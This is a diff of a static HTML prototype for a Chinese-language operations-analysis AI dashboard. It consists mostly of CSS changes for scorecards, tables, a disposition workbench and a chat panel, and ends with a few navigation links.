@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>运营分析智能体 · 静态原型</title>
+<title>运营分析智能体 · 双视角原型 v2</title>
 <style>
   :root{
     --bg:#f4f6fb; --card:#ffffff; --ink:#1b2437; --ink-2:#5a6478; --ink-3:#8d97ab;
@@ -31,84 +31,161 @@
   .nav a:hover{background:rgba(255,255,255,.06)}
   .dot{width:6px;height:6px;border-radius:50%;background:#5a6a8c}
   .nav a.on .dot{background:#6f9bff;box-shadow:0 0 0 4px rgba(111,155,255,.18)}
+  .nav-new{margin-left:auto;font-size:9px;font-weight:700;background:rgba(111,155,255,.18);
+    color:#9dbaff;padding:1px 5px;border-radius:4px;letter-spacing:.5px}
   .side-foot{margin-top:auto;font-size:11px;color:#5f6b85;padding:0 8px;line-height:1.7}
   /* ---------- 主区 ---------- */
   .main{padding:22px 26px 30px;min-width:0}
-  .topbar{display:flex;align-items:flex-start;justify-content:space-between;gap:16px;margin-bottom:20px}
+  .topbar{display:flex;align-items:flex-start;justify-content:space-between;gap:16px;margin-bottom:18px}
+  .topbar > div:first-child{flex:1 1 auto;min-width:0}
   h1{font-size:20px;margin:0 0 4px;font-weight:700;letter-spacing:-.2px}
-  .sub{color:var(--ink-3);font-size:12.5px}
-  .top-actions{display:flex;align-items:center;gap:10px;flex-shrink:0}
+  .sub{color:var(--ink-3);font-size:12.5px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .top-actions{display:flex;align-items:center;gap:10px;flex-shrink:0;flex-wrap:wrap;justify-content:flex-end}
   .seg{display:flex;background:#fff;border:1px solid var(--line);border-radius:10px;padding:3px;gap:2px}
   .seg button{border:0;background:transparent;color:var(--ink-2);font-size:12.5px;padding:6px 12px;
     border-radius:8px;cursor:pointer;font-family:inherit}
   .seg button.on{background:var(--brand-soft);color:var(--brand);font-weight:600}
+  .view-switch{border-color:#d5e0ff;background:#f7f9ff}
+  .view-switch button.on{background:var(--brand);color:#fff}
   .btn{border:1px solid var(--line);background:#fff;color:var(--ink);border-radius:10px;padding:8px 14px;
     font-size:13px;cursor:pointer;font-family:inherit;font-weight:500}
   .btn.primary{background:var(--brand);border-color:var(--brand);color:#fff;
     box-shadow:0 4px 12px rgba(36,80,230,.22)}
-  /* KPI */
-  .kpis{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;margin-bottom:16px}
-  .kpi{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);padding:14px 16px;box-shadow:var(--shadow)}
-  .kpi .label{font-size:12px;color:var(--ink-3);display:flex;align-items:center;gap:6px}
-  .kpi .val{font-size:26px;font-weight:700;letter-spacing:-.6px;margin:6px 0 2px;font-variant-numeric:tabular-nums}
-  .kpi .val small{font-size:13px;font-weight:600;color:var(--ink-3);margin-left:2px}
-  .kpi .delta{font-size:11.5px;color:var(--ink-3)}
-  .up{color:var(--red);font-weight:600}     /* 告警上升用红（国内习惯：涨=红） */
-  .down{color:var(--green);font-weight:600}
-  .tag{display:inline-block;font-size:11px;padding:1px 7px;border-radius:20px;font-weight:600}
-  .t-red{background:var(--red-soft);color:var(--red)} .t-amber{background:var(--amber-soft);color:var(--amber)}
-  .t-green{background:var(--green-soft);color:var(--green)} .t-violet{background:var(--violet-soft);color:var(--violet)}
-  .t-blue{background:var(--brand-soft);color:var(--brand)}
-  /* 网格 */
-  .row{display:grid;grid-template-columns:1.55fr 1fr;gap:14px;margin-bottom:14px}
   .card{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);
     box-shadow:var(--shadow);overflow:hidden}
-  .card-hd{display:flex;align-items:center;justify-content:space-between;padding:14px 16px 0}
+  .card-hd{display:flex;align-items:center;justify-content:space-between;padding:14px 16px 0;gap:10px}
   .card-hd h3{font-size:13.5px;margin:0;font-weight:650}
   .card-hd .hint{font-size:11.5px;color:var(--ink-3)}
-  .legend{display:flex;gap:12px;font-size:11.5px;color:var(--ink-2);padding:8px 16px 0}
-  .lg{display:flex;align-items:center;gap:5px}
-  .sw{width:14px;height:3px;border-radius:2px}
-  .chart-wrap{padding:6px 10px 12px}
-  svg{display:block;width:100%;height:auto}
-  .axis{font-size:10px;fill:#98a2b6}
-  /* 健康分布 */
-  .health{padding:10px 16px 16px}
-  .hbar{margin-bottom:11px}
-  .hbar .top{display:flex;justify-content:space-between;font-size:12px;margin-bottom:5px}
-  .hbar .top b{font-variant-numeric:tabular-nums;font-weight:650}
-  .track{height:7px;background:#f0f3f9;border-radius:6px;overflow:hidden}
-  .fill{height:100%;border-radius:6px}
-  .foot-note{font-size:11px;color:var(--ink-3);padding:0 16px 14px;line-height:1.6}
-  /* 对话 */
-  .chat{padding:6px 16px 16px}
-  .msg{display:flex;gap:10px;margin-bottom:16px}
-  .ava{width:26px;height:26px;border-radius:8px;flex-shrink:0;display:grid;place-items:center;
-    font-size:11px;font-weight:700;color:#fff}
-  .ava.user{background:#5a6478}
-  .ava.ai{background:linear-gradient(135deg,#3d6bff,#7a4dff)}
-  .bubble{background:#f7f9fd;border:1px solid var(--line);border-radius:12px;padding:10px 13px;
-    font-size:13px;color:var(--ink);max-width:100%}
-  .msg.user .bubble{background:var(--brand-soft);border-color:#dbe4ff;color:#1c3ea8}
-  .answer{background:#fff;border:1px solid var(--line);border-radius:12px;padding:14px 15px}
-  .answer h4{margin:0 0 8px;font-size:13px;font-weight:650;display:flex;align-items:center;gap:7px}
-  .answer p{margin:0 0 10px;font-size:13px;color:var(--ink-2);line-height:1.65}
-  .evidence{display:flex;flex-wrap:wrap;gap:6px;margin:2px 0 12px}
-  .chip{font-size:11.5px;color:var(--brand);background:var(--brand-soft);border:1px solid #dbe4ff;
-    padding:3px 9px;border-radius:20px;cursor:pointer}
-  .chip:hover{background:#e2e9ff}
-  .sugg{border-top:1px dashed var(--line);padding-top:12px}
-  .sugg .row-s{display:flex;align-items:flex-start;gap:9px;margin-bottom:9px}
-  .num{width:17px;height:17px;border-radius:5px;background:#eef1f7;color:var(--ink-2);font-size:10.5px;
-    display:grid;place-items:center;flex-shrink:0;font-weight:700;margin-top:1px}
-  .sugg .txt{font-size:12.5px;color:var(--ink);line-height:1.55}
-  .sugg .txt em{font-style:normal;color:var(--ink-3);font-size:11.5px;display:block;margin-top:2px}
-  .answer-foot{display:flex;align-items:center;justify-content:space-between;margin-top:12px;
-    font-size:11.5px;color:var(--ink-3)}
-  .answer-foot .acts{display:flex;gap:8px}
-  .mini{border:1px solid var(--line);background:#fff;border-radius:8px;padding:4px 10px;font-size:11.5px;
-    cursor:pointer;font-family:inherit;color:var(--ink-2)}
-  .mini.brand{color:var(--brand);border-color:#d5e0ff;background:#f7f9ff}
+  .row{display:grid;grid-template-columns:1.35fr 1fr;gap:14px;margin-bottom:14px}
+  .row.even{grid-template-columns:1fr 1fr}
+  .row.wide{grid-template-columns:1.15fr 1fr}
+  .tag{display:inline-block;font-size:11px;padding:1px 7px;border-radius:20px;font-weight:600;white-space:nowrap}
+  .t-red{background:var(--red-soft);color:var(--red)} .t-amber{background:var(--amber-soft);color:var(--amber)}
+  .t-green{background:var(--green-soft);color:var(--green)} .t-violet{background:var(--violet-soft);color:var(--violet)}
+  .t-blue{background:var(--brand-soft);color:var(--brand)} .t-gray{background:#f0f3f9;color:var(--ink-3)}
+  .up{color:var(--red);font-weight:600} .down{color:var(--green);font-weight:600}
+  /* ---------- 结论条 ---------- */
+  .verdict{display:flex;align-items:stretch;gap:0;background:#fff;border:1px solid var(--line);
+    border-radius:var(--radius);box-shadow:var(--shadow);margin-bottom:14px;overflow:hidden}
+  .verdict-mark{width:6px;background:var(--amber);flex-shrink:0}
+  .verdict-body{padding:14px 18px;flex:1;min-width:0}
+  .verdict-title{font-size:15px;font-weight:650;margin-bottom:6px}
+  .verdict-title b{color:var(--amber)}
+  .verdict-body p{margin:0;font-size:13px;color:var(--ink-2);line-height:1.65}
+  .verdict-body p b{color:var(--ink);font-weight:600}
+  .verdict-side{display:flex;flex-direction:column;justify-content:center;gap:8px;
+    padding:14px 18px;border-left:1px solid var(--line);flex-shrink:0;background:#fbfcfe}
+  .vs-item{font-size:11.5px;color:var(--ink-3);display:flex;gap:8px;align-items:baseline;white-space:nowrap}
+  .vs-item b{font-size:13px;color:var(--ink)}
+  /* ---------- 记分卡 ---------- */
+  .kpis{display:grid;grid-template-columns:repeat(5,1fr);gap:12px;margin-bottom:14px}
+  .kpi{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);
+    padding:13px 14px;box-shadow:var(--shadow)}
+  .kpi .label{font-size:12px;color:var(--ink-3);display:flex;align-items:center;gap:6px;min-height:18px}
+  .kpi .val{font-size:23px;font-weight:700;letter-spacing:-.5px;margin:5px 0 3px;font-variant-numeric:tabular-nums}
+  .kpi .val small{font-size:12px;font-weight:600;color:var(--ink-3);margin-left:2px}
+  .kpi .delta{font-size:11px;color:var(--ink-3);line-height:1.5}
+  /* ---------- 表格 ---------- */
+  table.tbl{width:100%;border-collapse:collapse;font-size:12.5px}
+  table.tbl th{text-align:left;font-weight:500;color:var(--ink-3);font-size:11.5px;
+    padding:8px 10px;border-bottom:1px solid var(--line);white-space:nowrap}
+  table.tbl td{padding:9px 10px;border-bottom:1px solid #f2f5fa;vertical-align:middle}
+  table.tbl tr:last-child td{border-bottom:0}
+  table.tbl td.num{font-variant-numeric:tabular-nums;text-align:right}
+  table.tbl tr.hot td{background:#fffafa}
+  .tbl-wrap{padding:6px 6px 8px}
+  .bar-cell{display:flex;align-items:center;gap:7px}
+  .bar-cell .track{width:52px;height:5px;background:#f0f3f9;border-radius:4px;overflow:hidden;flex-shrink:0}
+  .bar-cell .track i{display:block;height:100%;border-radius:4px}
+  .deg{font-size:11.5px;color:var(--ink-2);font-variant-numeric:tabular-nums}
+  /* ---------- 合规 ---------- */
+  .comp{padding:12px 16px 16px}
+  .comp-top{display:flex;align-items:baseline;gap:8px;margin-bottom:10px}
+  .comp-top .big{font-size:30px;font-weight:700;letter-spacing:-1px;font-variant-numeric:tabular-nums}
+  .comp-top .big small{font-size:13px;color:var(--ink-3);font-weight:600}
+  .comp-top .txt{font-size:11.5px;color:var(--ink-3);line-height:1.5}
+  .stack{display:flex;height:9px;border-radius:5px;overflow:hidden;margin-bottom:9px}
+  .stack i{display:block;height:100%}
+  .comp-lg{display:flex;gap:14px;font-size:11.5px;color:var(--ink-2);margin-bottom:12px}
+  .comp-lg span{display:flex;align-items:center;gap:5px}
+  .comp-lg em{width:8px;height:8px;border-radius:2px;display:block}
+  .gap-item{display:flex;gap:9px;padding:9px 0;border-top:1px dashed var(--line)}
+  .gap-item .idx{width:16px;height:16px;border-radius:4px;background:var(--red-soft);color:var(--red);
+    font-size:10px;font-weight:700;display:grid;place-items:center;flex-shrink:0;margin-top:2px}
+  .gap-item .txt{font-size:12px;line-height:1.55}
+  .gap-item .txt em{font-style:normal;display:block;color:var(--ink-3);font-size:11.5px;margin-top:2px}
+  /* ---------- 效能 ---------- */
+  .eff{display:grid;grid-template-columns:1fr 1fr;gap:1px;background:var(--line);
+    border-top:1px solid var(--line);margin-top:12px}
+  .eff-i{background:#fff;padding:13px 15px}
+  .eff-i .k{font-size:11.5px;color:var(--ink-3);margin-bottom:4px}
+  .eff-i .v{font-size:19px;font-weight:700;letter-spacing:-.4px;font-variant-numeric:tabular-nums}
+  .eff-i .v small{font-size:11.5px;font-weight:600;color:var(--ink-3);margin-left:2px}
+  .eff-i .n{font-size:11px;color:var(--ink-3);margin-top:2px}
+  /* ---------- 时间线 ---------- */
+  .tl{padding:12px 16px 16px}
+  .tl-i{display:flex;gap:11px;padding-bottom:13px;position:relative}
+  .tl-i:last-child{padding-bottom:0}
+  .tl-i::before{content:"";position:absolute;left:4px;top:13px;bottom:0;width:1px;background:var(--line)}
+  .tl-i:last-child::before{display:none}
+  .tl-dot{width:9px;height:9px;border-radius:50%;flex-shrink:0;margin-top:4px;position:relative;z-index:1}
+  .tl-b{font-size:12.5px;line-height:1.55}
+  .tl-b em{font-style:normal;display:block;color:var(--ink-3);font-size:11.5px;margin-top:2px}
+  /* ---------- 待决策 ---------- */
+  .decide{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;padding:12px 16px 16px}
+  .dc{border:1px solid var(--line);border-radius:11px;padding:12px 13px;background:#fff;
+    display:flex;flex-direction:column}
+  .dc .hd{display:flex;align-items:center;justify-content:space-between;margin-bottom:7px}
+  .dc .hd b{font-size:12.5px;font-weight:650}
+  .dc p{margin:0 0 8px;font-size:12px;color:var(--ink-2);line-height:1.6}
+  .dc p b{color:var(--ink);font-weight:600}
+  .dc .acts{display:flex;gap:6px;margin-top:auto}
+  .dc .acts button{flex:1;border:1px solid var(--line);background:#fff;border-radius:7px;padding:5px;
+    font-size:11.5px;font-family:inherit;cursor:pointer;color:var(--ink-2)}
+  .dc .acts button.pri{background:var(--brand);border-color:var(--brand);color:#fff;font-weight:600}
+  /* ---------- 运营视图 ---------- */
+  .shift{background:#fff;border:1px solid var(--line);border-radius:var(--radius);box-shadow:var(--shadow);
+    padding:14px 18px;margin-bottom:14px;display:flex;align-items:center;gap:24px;flex-wrap:wrap}
+  .shift .lbl{font-size:12px;color:var(--ink-3);margin-bottom:4px}
+  .shift .prog{flex:1;min-width:220px}
+  .shift .prog .bar{height:8px;background:#f0f3f9;border-radius:5px;display:flex;overflow:hidden}
+  .shift .prog .bar i{display:block;height:100%}
+  .shift .prog .lg{display:flex;gap:14px;font-size:11px;color:var(--ink-3);margin-top:6px}
+  .shift .prog .lg span{display:flex;align-items:center;gap:5px}
+  .shift .prog .lg em{width:7px;height:7px;border-radius:2px;display:block}
+  .shift .stat{text-align:center;flex-shrink:0}
+  .shift .stat b{display:block;font-size:21px;font-weight:700;letter-spacing:-.4px}
+  .shift .stat span{font-size:11px;color:var(--ink-3)}
+  /* 处置工作台 */
+  .detail{display:grid;grid-template-columns:1.05fr 1fr;gap:1px;background:var(--line)}
+  .detail > div{background:#fff;padding:14px 16px}
+  .kv{display:flex;gap:10px;font-size:12px;line-height:1.6;margin-bottom:5px}
+  .kv .k{color:var(--ink-3);width:66px;flex-shrink:0}
+  .kv .v{color:var(--ink);min-width:0;word-break:break-all}
+  .sec-t{font-size:11px;color:var(--ink-3);letter-spacing:.4px;margin:13px 0 7px;
+    padding-top:11px;border-top:1px dashed var(--line)}
+  .sec-t:first-child{margin-top:0;padding-top:0;border-top:0}
+  .tree{font-family:ui-monospace,Consolas,Menlo,monospace;font-size:11.5px;color:var(--ink-2);
+    line-height:1.8;background:#fafbfe;border:1px solid var(--line);border-radius:8px;padding:9px 11px;
+    white-space:pre;overflow-x:auto}
+  .tree b{color:var(--red);font-weight:600}
+  .code{font-family:ui-monospace,Consolas,Menlo,monospace;font-size:11.5px;background:#fafbfe;
+    border:1px solid var(--line);border-radius:8px;padding:9px 11px;color:var(--ink);
+    overflow-x:auto;white-space:pre-wrap;word-break:break-all;line-height:1.7}
+  .caps{display:flex;flex-wrap:wrap;gap:5px;margin:2px 0 7px}
+  .cap{font-size:10.5px;padding:2px 7px;border-radius:20px;border:1px solid var(--line);
+    background:#fafbfe;color:var(--ink-3);font-weight:500}
+  .cap.ok{color:var(--green);border-color:#cde9dc;background:var(--green-soft)}
+  .cap.warn{color:var(--amber);border-color:#f0e0bf;background:var(--amber-soft)}
+  .cap.bad{color:var(--red);border-color:#f5d4d0;background:var(--red-soft)}
+  .cap-note{font-size:11px;color:var(--amber);background:var(--amber-soft);border-radius:7px;
+    padding:6px 9px;line-height:1.6;margin-bottom:9px}
+  .acts-row{display:flex;gap:7px;flex-wrap:wrap;margin-top:12px;padding-top:12px;border-top:1px solid var(--line)}
+  .act{border:1px solid var(--line);background:#fff;border-radius:8px;padding:6px 11px;
+    font-size:12px;font-family:inherit;cursor:pointer;color:var(--ink-2);font-weight:500}
+  .act.danger{background:var(--red);border-color:var(--red);color:#fff}
+  .act.pri{background:var(--brand);border-color:var(--brand);color:#fff}
+  .act.ok{background:var(--green-soft);border-color:#cde9dc;color:var(--green)}
   /* 右栏 */
   .aside{padding:22px 20px 26px 0}
   .aside-inner{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);
@@ -126,21 +203,195 @@
   .conf{display:flex;align-items:center;gap:5px}
   .conf .bar{width:34px;height:3px;border-radius:2px;background:#e9edf5;overflow:hidden}
   .conf .bar i{display:block;height:100%;background:var(--brand)}
+  .q{border:1px dashed #d5e0ff;background:#f7f9ff;border-radius:10px;padding:10px 12px;margin-bottom:8px;
+    font-size:12px;color:#1c3ea8;cursor:pointer;line-height:1.55}
+  .q:hover{background:#eef3ff}
+  .q em{font-style:normal;display:block;font-size:11px;color:#6b7cad;margin-top:3px}
   .stamp{margin-top:14px;border-top:1px solid var(--line);padding-top:12px;
     font-size:11px;color:var(--ink-3);line-height:1.7}
-  @media (max-width:1280px){
-    .shell{grid-template-columns:200px minmax(0,1fr)}
-    .aside{display:none}
-  }
-  @media (max-width:920px){
+  @media (max-width:1280px){ .shell{grid-template-columns:200px minmax(0,1fr)} .aside{display:none} }
+  /* ==================== 智能问答 ==================== */
+  .chat-wrap{display:grid;grid-template-columns:184px minmax(0,1fr);gap:14px;
+    height:calc(100vh - 126px);min-height:748px}
+  /* 会话列表 */
+  .conv{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);
+    box-shadow:var(--shadow);display:flex;flex-direction:column;overflow:hidden}
+  .conv-hd{padding:10px 10px 9px;border-bottom:1px solid var(--line);flex-shrink:0}
+  .conv-new{width:100%;border:1px solid #d5e0ff;background:#f7f9ff;color:var(--brand);border-radius:9px;
+    padding:7px;font-size:12px;font-weight:600;cursor:pointer;font-family:inherit}
+  .conv-new:hover{background:#eef3ff}
+  .conv-list{padding:5px;overflow:auto;flex:1;min-height:0}
+  .conv-i{padding:8px 9px;border-radius:9px;cursor:pointer;margin-bottom:1px}
+  .conv-i:hover{background:#f7f9fc}
+  .conv-i.on{background:var(--brand-soft)}
+  .conv-i .t{font-size:12px;font-weight:550;line-height:1.45;margin-bottom:3px;color:var(--ink);
+    display:-webkit-box;-webkit-line-clamp:2;-webkit-box-orient:vertical;overflow:hidden}
+  .conv-i.on .t{color:var(--brand)}
+  .conv-i .m{font-size:10px;color:var(--ink-3);display:flex;gap:5px;align-items:center}
+  .conv-i .m i{width:3px;height:3px;border-radius:50%;background:#c8d1e4;display:block;flex-shrink:0}
+  .conv-foot{padding:8px 11px;border-top:1px solid var(--line);font-size:10px;color:var(--ink-3);
+    line-height:1.65;flex-shrink:0}
+  /* 对话主体 */
+  .chat{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);
+    box-shadow:var(--shadow);display:flex;flex-direction:column;overflow:hidden;min-width:0}
+  .chat-hd{display:flex;align-items:center;gap:10px;padding:10px 15px;border-bottom:1px solid var(--line);
+    background:#fbfcfe;flex-shrink:0}
+  .av-lg{width:30px;height:30px;border-radius:9px;display:grid;place-items:center;color:#fff;
+    font-size:11.5px;font-weight:700;flex-shrink:0}
+  .chat-hd .who{min-width:0;flex:1}
+  .chat-hd .who b{font-size:13px;display:block;line-height:1.35}
+  .chat-hd .who span{font-size:10.5px;color:var(--ink-3);display:block;white-space:nowrap;
+    overflow:hidden;text-overflow:ellipsis}
+  .chat-hd .meta{display:flex;gap:6px;align-items:center;flex-shrink:0}
+  .badge{font-size:10.5px;color:var(--ink-2);background:#fff;border:1px solid var(--line);
+    border-radius:20px;padding:2px 9px;white-space:nowrap}
+  .badge.live{border-color:#cde9dc;background:var(--green-soft);color:var(--green)}
+  /* 快捷提问 */
+  .sug{display:flex;gap:6px;padding:9px 15px 0;flex-shrink:0;flex-wrap:wrap;row-gap:6px}
+  .sg{flex-shrink:0;border:1px dashed #d5e0ff;background:#f7f9ff;color:#1c3ea8;border-radius:20px;
+    padding:4px 11px;font-size:11.5px;cursor:pointer;white-space:nowrap;font-family:inherit}
+  .sg:hover{background:#eef3ff}
+  /* 消息流 */
+  .stream{flex:1;overflow:auto;padding:14px 15px 6px;min-height:0}
+  .msg{display:flex;gap:9px;margin-bottom:17px}
+  .msg.user{justify-content:flex-end}
+  .av-sm{width:25px;height:25px;border-radius:8px;display:grid;place-items:center;color:#fff;
+    font-size:10px;font-weight:700;flex-shrink:0;margin-top:1px}
+  .bubble{max-width:76%;background:var(--brand);color:#fff;border-radius:12px 12px 2px 12px;
+    padding:9px 13px;font-size:12.8px;line-height:1.65}
+  .bubble code{background:rgba(255,255,255,.2);padding:1px 4px;border-radius:4px;font-size:11.5px}
+  .ans{flex:1;min-width:0}
+  .ans-hd{display:flex;align-items:center;gap:7px;margin-bottom:7px;flex-wrap:wrap}
+  .ans-hd b{font-size:12.5px}
+  .ans-hd .mt{font-size:10.5px;color:var(--ink-3)}
+  /* 执行过程 */
+  .steps{border:1px solid var(--line);border-radius:10px;background:#fbfcfe;margin-bottom:10px;overflow:hidden}
+  .steps-hd{display:flex;align-items:center;gap:7px;padding:7px 11px;cursor:pointer;
+    font-size:11.5px;color:var(--ink-2);user-select:none}
+  .steps-hd .ic{width:14px;height:14px;border-radius:4px;background:var(--green-soft);color:var(--green);
+    font-size:9px;display:grid;place-items:center;flex-shrink:0}
+  .steps-hd .chev{margin-left:auto;color:var(--brand);font-size:11px}
+  .steps-body{border-top:1px solid var(--line);padding:8px 11px 9px;display:none}
+  .steps.open .steps-body{display:block}
+  .step{display:flex;gap:7px;font-size:11.3px;color:var(--ink-2);padding:2.5px 0;line-height:1.55}
+  .step .n{width:14px;height:14px;border-radius:50%;background:#eef2ff;color:var(--brand);
+    font-size:9px;font-weight:700;display:grid;place-items:center;flex-shrink:0;margin-top:2px}
+  .step code{font-family:"SFMono-Regular",Consolas,monospace;font-size:10.5px;background:#f0f3f9;
+    padding:0 4px;border-radius:4px;color:#42506b}
+  .step .r{margin-left:auto;color:var(--ink-3);white-space:nowrap;font-variant-numeric:tabular-nums}
+  .steps-note{font-size:10.5px;color:var(--ink-3);margin-top:6px;padding-top:6px;
+    border-top:1px dashed var(--line)}
+  /* 结论 */
+  .concl{border-left:3px solid var(--red);background:#fffaf9;border-radius:0 9px 9px 0;
+    padding:9px 12px;margin-bottom:10px}
+  .concl.amber{border-left-color:var(--amber);background:#fffdf7}
+  .concl.blue{border-left-color:var(--brand);background:#f8faff}
+  .concl.violet{border-left-color:var(--violet);background:#fbf9ff}
+  .concl .t{font-size:13px;font-weight:650;margin-bottom:3px}
+  .concl p{margin:0;font-size:12px;color:var(--ink-2);line-height:1.65}
+  .concl p b{color:var(--ink);font-weight:600}
+  /* 依据 */
+  .ev-list{display:grid;gap:6px;margin-bottom:10px}
+  .ev{border:1px solid var(--line);border-radius:9px;padding:7px 10px;background:#fff;display:flex;gap:8px}
+  .ev .no{width:17px;height:17px;border-radius:5px;background:#f0f3f9;color:var(--ink-2);
+    font-size:10px;font-weight:700;display:grid;place-items:center;flex-shrink:0;margin-top:1px}
+  .ev .bd{font-size:11.8px;line-height:1.55;min-width:0}
+  .ev .bd b{font-weight:600}
+  .ev .bd em{font-style:normal;color:var(--ink-3);font-size:10.5px;display:block;margin-top:2px}
+  .ev code,.ans-p code{font-family:"SFMono-Regular",Consolas,monospace;font-size:10.8px;
+    background:#f5f7fb;padding:1px 4px;border-radius:4px;word-break:break-all;color:#42506b}
+  .ans-p{margin:0 0 10px;font-size:12px;color:var(--ink-2);line-height:1.7}
+  .ans-p b{color:var(--ink);font-weight:600}
+  /* 小表 */
+  table.tbl.sm td{padding:6px 8px;font-size:11.5px}
+  table.tbl.sm th{padding:6px 8px;font-size:10.8px}
+  .tbl-box{border:1px solid var(--line);border-radius:9px;overflow:hidden;margin-bottom:10px}
+  /* 动作 */
+  .ans-acts{display:flex;gap:6px;flex-wrap:wrap;align-items:center;margin-bottom:2px}
+  .ans-acts .cf{font-size:10.5px;color:var(--amber);margin-left:2px}
+  .risk-note{margin-top:8px;font-size:11px;color:var(--amber);background:var(--amber-soft);
+    border-radius:8px;padding:7px 10px;line-height:1.6}
+  .fb{display:flex;gap:11px;margin-top:9px;padding-top:8px;border-top:1px dashed var(--line);
+    font-size:10.5px;color:var(--ink-3)}
+  .fb span{cursor:pointer}
+  .fb span:hover{color:var(--brand)}
+  .fb .rt{margin-left:auto}
+  /* SOP 步骤 */
+  .sop{display:grid;gap:6px;margin-bottom:10px}
+  .sop-i{display:flex;gap:9px;border:1px solid var(--line);border-radius:9px;padding:8px 10px;background:#fff}
+  .sop-i .s{width:18px;height:18px;border-radius:50%;background:var(--amber-soft);color:var(--amber);
+    font-size:10px;font-weight:700;display:grid;place-items:center;flex-shrink:0;margin-top:1px}
+  .sop-i .bd{font-size:11.8px;line-height:1.5;min-width:0}
+  .sop-i .bd b{font-weight:600;display:block}
+  .sop-i .bd em{font-style:normal;color:var(--ink-3);font-size:10.5px;display:block;margin-top:2px}
+  /* 切换提示 */
+  .switch-note{display:flex;align-items:center;gap:8px;margin:0 0 15px;font-size:10.5px;
+    color:var(--ink-3);white-space:nowrap}
+  .switch-note:before,.switch-note:after{content:"";height:1px;background:var(--line);flex:1}
+  /* 输入区 */
+  .composer{border-top:1px solid var(--line);padding:9px 14px 11px;background:#fbfcfe;flex-shrink:0}
+  .chips{display:flex;gap:5px;flex-wrap:wrap;margin-bottom:7px;align-items:center}
+  .chip{display:inline-flex;align-items:center;gap:5px;border:1px solid var(--line);background:#fff;
+    border-radius:20px;padding:2.5px 9px;font-size:11px;color:var(--ink-2);white-space:nowrap}
+  .chip.agent{border-color:#cdd9ff;background:var(--brand-soft);color:var(--brand);font-weight:600}
+  .chip.skill{border-color:#e2e8f3}
+  .chip .x{cursor:pointer;color:var(--ink-3);font-size:12px;line-height:1}
+  .chip .x:hover{color:var(--red)}
+  .chip.add{border-style:dashed;cursor:pointer;color:var(--ink-3)}
+  .chip.add:hover{border-color:var(--brand);color:var(--brand)}
+  .box{display:flex;gap:8px;align-items:flex-end;border:1px solid var(--line);background:#fff;
+    border-radius:11px;padding:7px 9px}
+  .box:focus-within{border-color:#c3d2ff;box-shadow:0 0 0 3px rgba(36,80,230,.07)}
+  .box textarea{flex:1;border:0;outline:0;resize:none;font-family:inherit;font-size:12.8px;
+    line-height:1.6;max-height:88px;background:transparent;color:var(--ink);padding:3px 0}
+  .send{border:0;background:var(--brand);color:#fff;border-radius:9px;padding:7px 15px;font-size:12.3px;
+    font-weight:600;cursor:pointer;font-family:inherit;flex-shrink:0}
+  .send:disabled{background:#c3cfe8;cursor:not-allowed}
+  .c-hint{font-size:10.3px;color:var(--ink-3);margin-top:6px;line-height:1.6}
+  /* 思考中 */
+  .dots{display:inline-flex;gap:3px;align-items:center;height:14px}
+  .dots i{width:4px;height:4px;border-radius:50%;background:#b9c4d8;animation:bl 1.1s infinite}
+  .dots i:nth-child(2){animation-delay:.16s}
+  .dots i:nth-child(3){animation-delay:.32s}
+  @keyframes bl{0%,60%,100%{opacity:.35}30%{opacity:1}}
+  /* 右栏：智能体与 Skill */
+  .ag{border:1px solid var(--line);border-radius:10px;padding:8px 9px;margin-bottom:6px;
+    background:#fff;display:flex;gap:8px;cursor:pointer;align-items:flex-start}
+  .ag:hover{border-color:#d5e0ff}
+  .ag.on{border-color:#c3d2ff;background:#f7f9ff;box-shadow:0 0 0 2px rgba(36,80,230,.06)}
+  .ag .av{width:24px;height:24px;border-radius:7px;display:grid;place-items:center;color:#fff;
+    font-size:10px;font-weight:700;flex-shrink:0}
+  .ag .tx{min-width:0;flex:1}
+  .ag .tx b{font-size:12px;display:block;line-height:1.4}
+  .ag .tx span{font-size:10.3px;color:var(--ink-3);display:block;line-height:1.5}
+  .ag .pk{width:6px;height:6px;border-radius:50%;background:var(--brand);flex-shrink:0;margin-top:8px;
+    display:none}
+  .ag.on .pk{display:block}
+  .skl{display:flex;align-items:center;gap:8px;padding:6px 0;border-top:1px solid #f2f5fa}
+  .skl:first-of-type{border-top:0;padding-top:2px}
+  .skl .nm{flex:1;min-width:0}
+  .skl .nm b{font-weight:550;display:block;font-size:11.8px;line-height:1.4}
+  .skl .nm em{font-style:normal;font-size:10.2px;color:var(--ink-3);display:block;line-height:1.45}
+  .sw{width:29px;height:16px;border-radius:20px;background:#dfe6f2;position:relative;cursor:pointer;
+    flex-shrink:0;transition:.15s}
+  .sw.on{background:var(--brand)}
+  .sw i{position:absolute;top:2px;left:2px;width:12px;height:12px;border-radius:50%;background:#fff;
+    transition:.15s;box-shadow:0 1px 2px rgba(0,0,0,.15)}
+  .sw.on i{left:15px}
+  .kv{border:1px solid var(--line);border-radius:9px;background:#fff;padding:8px 10px;margin-bottom:6px}
+  .kv .k{font-size:10.3px;color:var(--ink-3);margin-bottom:2px}
+  .kv .v{font-size:11.8px;line-height:1.5}
+  .kv .v b{font-weight:600}
+  @media (max-width:980px){
     .shell{grid-template-columns:1fr}.side{display:none}
-    .kpis{grid-template-columns:repeat(2,1fr)}.row{grid-template-columns:1fr}
+    .kpis{grid-template-columns:repeat(2,1fr)}.row,.row.even,.row.wide{grid-template-columns:1fr}
+    .detail{grid-template-columns:1fr}
+    .chat-wrap{grid-template-columns:1fr;height:auto}.conv{display:none}
   }
 </style>
 </head>
 <body>
 <div class="shell">
-  <!-- 左导航 -->
   <aside class="side">
     <div class="logo">
       <div class="logo-mark">XD</div>
@@ -148,10 +399,10 @@
     </div>
     <nav class="nav">
       <div class="nav-group">运营分析</div>
-      <a class="on" href="#"><i class="dot"></i>态势总览</a>
-      <a href="#"><i class="dot"></i>智能问答</a>
+      <a class="on" href="#" data-nav="exec"><i class="dot"></i>智能分析</a>
+      <a href="#" data-nav="chat"><i class="dot"></i>运营问答<span class="nav-new">AI</span></a>
       <a href="#"><i class="dot"></i>报告中心</a>
